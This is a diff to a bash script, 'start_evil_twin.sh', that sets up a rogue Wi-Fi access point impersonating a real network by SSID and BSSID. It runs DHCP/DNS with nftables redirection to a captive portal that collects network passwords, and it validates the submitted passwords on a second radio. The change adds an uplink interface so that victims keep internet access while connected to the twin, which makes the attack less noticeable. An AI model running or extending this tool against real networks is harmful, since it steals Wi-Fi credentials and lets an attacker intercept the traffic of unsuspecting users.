@@ -1,14 +1,19 @@
 #!/usr/bin/env bash
 # 03 start_evil_twin.sh — bring up the twin + DHCP/DNS + portal.
-# Usage: sudo ./start.sh <ap_iface> <ssid> <channel> [check_iface] [real_bssid]
+# Usage: sudo ./start.sh <ap_iface> <ssid> <channel> [check_iface] [real_bssid] [egress_iface]
 # check_iface is a second (managed) radio used to validate submitted PSKs.
+# egress_iface is the backhaul/uplink used for client masquerade (default: default route).
 set -euo pipefail
 
-AP=${1:?usage: $0 <ap_iface> <ssid> <channel> [check_iface] [bssid]}
+AP=${1:?usage: $0 <ap_iface> <ssid> <channel> [check_iface] [bssid] [egress_iface]}
 SSID=${2:?ssid required}
 CH=${3:?channel required}
 CHK=${4:-}
 BSSID=${5:-}
+EGRESS=${6:-}
+if [[ -z "$EGRESS" ]]; then
+  EGRESS=$(ip route show default 2>/dev/null | awk '/^default/{print $5; exit}' || true)
+fi
 HERE=$(cd "$(dirname "$0")" && pwd)
 cd "$HERE/.."
 mkdir -p out
@@ -45,7 +50,12 @@ nft add table inet twin
 nft 'add chain inet twin pre { type nat hook prerouting priority -100; }'
 nft 'add chain inet twin post { type nat hook postrouting priority 100; }'
 nft add rule inet twin pre ip daddr 10.13.37.1 tcp dport { 80, 443 } redirect to :8080
-nft add rule inet twin post ip saddr 10.13.37.0/24 oifname "$AP" masquerade
+if [[ -n "$EGRESS" && "$EGRESS" != "$AP" ]]; then
+  nft add rule inet twin post ip saddr 10.13.37.0/24 oifname "$EGRESS" masquerade
+else
+  [[ -n "$EGRESS" ]] && echo "[!] egress=$EGRESS equals AP iface; masquerade skipped" \
+    || echo "[!] no default route: clients get portal only, no internet (set egress_iface)"
+fi
 
 dnsmasq -C out/dnsmasq-run.conf --no-daemon > out/dnsmasq.log 2>&1 & DPID=$!
 python3 "$HERE/portal/server.py" --port 8080 --ssid "$SSID" \
